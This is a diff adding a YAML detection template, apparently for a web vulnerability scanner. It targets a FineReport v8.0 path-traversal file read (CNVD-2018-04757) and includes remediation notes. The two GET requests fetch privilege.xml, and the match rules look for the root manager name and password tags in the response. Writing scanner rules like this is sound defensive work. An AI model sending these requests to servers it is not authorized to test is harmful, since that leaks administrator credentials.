@@ -1,0 +1,102 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2292
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: /WebReport/ReportServer?op=chart&cmd=get_geo_json&resourcepath=privilege.xml
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第1步：来源 POC 原始请求（匹配语义原样保留）
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /ReportServer?op=chart&cmd=get_geo_json&resourcepath=privilege.xml
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第2步：来源 POC 原始请求（匹配语义原样保留）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: status
+    ResponseIndex: 0
+    Target: ""
+    Condition: equals
+    Content: "200"
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 0
+    Target: body
+    Condition: contains_all
+    Content: |-
+      <rootManagerName>
+      <rootManagerPassword>
+    Logic: and
+    SpecialRules: []
+  - MatchType: status
+    ResponseIndex: 1
+    Target: ""
+    Condition: equals
+    Content: "200"
+    Logic: or
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains_all
+    Content: |-
+      <rootManagerName>
+      <rootManagerPassword>
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - finereport
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: FineReport v8.0 Fileread CNVD-2018-04757
+    Description: |-
+      FineReport v8.0 Fileread.
+      判定依据：`resourcepath=privilege.xml` 被当资源读走，响应体就是 FineReport 权限配置文件，**必然同时含** `<rootManagerName>` 与 `<rootManagerPassword>`（上游 nuclei `finereport-path-traversal.yaml` 的 word(body) 两串 and + status 200）。原规则用的 `CDATA` 太泛（任何 XML/SVG/脚本都可能含），且 4 条规则全 or = "任一步回 200 即命中"；现为「两步各自 status+特征 AND，两组之间 or」。
+      特征随目标版本/部署变化时可能漏报；命中后建议人工复核确认。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: app="fanruansem-FineReport"
+  en:
+    Name: FineReport v8.0 Fileread CNVD-2018-04757
+    Description: |-
+      FineReport v8.0 Fileread.
+      The response of `resourcepath=privilege.xml` is the FineReport privilege config, which always contains both `<rootManagerName>` and `<rootManagerPassword>` (upstream nuclei `finereport-path-traversal.yaml`). The old `CDATA` marker was far too broad and the all-OR chain meant "any step returning 200 matches"; now each path is status+signature AND and the two paths are OR-ed.
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: FineReport
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.cnvd.org.cn/flaw/show/CNVD-2018-04757
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
